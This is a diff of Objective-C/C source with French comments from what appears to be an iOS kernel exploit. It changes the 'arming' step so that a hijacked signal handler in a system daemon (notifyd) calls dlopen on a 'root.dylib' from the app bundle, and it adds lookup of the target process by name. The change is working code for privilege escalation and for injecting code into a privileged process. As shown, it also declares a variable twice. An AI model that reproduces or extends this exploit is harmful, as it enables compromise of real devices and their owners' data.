@@ -2199,7 +2199,16 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // fichier de l'app.  Si /private/var/tmp/T apparait, system()
             // fonctionne dans notifyd et c'etait le motif glob qui
             // n'etait pas developpe ; sinon system() y est refuse.
-            NSString *cmdPath = @"/private/var/tmp/T";
+            // v235 : dlopen recoit un chemin, pas un motif glob.  Le bundle
+            // est a la meme adresse sur le systeme de fichiers pour les
+            // deux processus, donc le chemin lu ici est valable la-bas.
+            NSString *dylibPath = [bundlePath
+                stringByAppendingPathComponent:@"root.dylib"];
+            NSString *cmdPath = dylibPath;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_DYLIB chemin=%@ present=%d", dylibPath,
+                ([[NSFileManager defaultManager]
+                    fileExistsAtPath:dylibPath] ? 1 : 0)]];
             NSError *werr = nil;
             BOOL wShort = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding
@@ -2213,6 +2222,32 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
             // ---------- 1) la cible ----------
             const char *pidEnv = getenv("KRW_TARGET_PID");
+            const char *nameEnv = getenv("KRW_TARGET_NAME");
+            int tpid = pidEnv ? atoi(pidEnv) : 110;
+            if (nameEnv && nameEnv[0]) {
+                // v235 : la cible par nom.  proc_listallpids / proc_name
+                // sont des appels de l'espace utilisateur : aucune
+                // operation ANE.
+                int cap = proc_listallpids(NULL, 0);
+                if (cap <= 0) cap = 512;
+                pid_t *pids = (pid_t *)malloc((size_t)cap *
+                                                 sizeof(pid_t));
+                int got = pids ? proc_listallpids(pids, cap *
+                                                       (int)sizeof(pid_t))
+                                : 0;
+                for (int i = 0; i < got; i++) {
+                    char nm[64];
+                    memset(nm, 0, sizeof(nm));
+                    if (proc_name(pids[i], nm, sizeof(nm)) <= 0) continue;
+                    if (strcmp(nm, nameEnv) == 0) {
+                        tpid = pids[i];
+                        break;
+                    }
+                }
+                if (pids) free(pids);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_NOM nom=%s pid=%d", nameEnv, tpid]];
+            }
             int tpid = pidEnv ? atoi(pidEnv) : 110;
             const char *procEnv = getenv("KRW_TARGET_PROC");
             uint64_t dc = 0, dt = 0, dth = 0, dtro = 0, dcred = 0;
@@ -2400,7 +2435,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 4) l'armement ----------
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
-            void *sy = dlsym(RTLD_DEFAULT, "creat");
+            void *sy = dlsym(RTLD_DEFAULT, "dlopen");
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
             q40 = krw_transport_quiesce(3000);
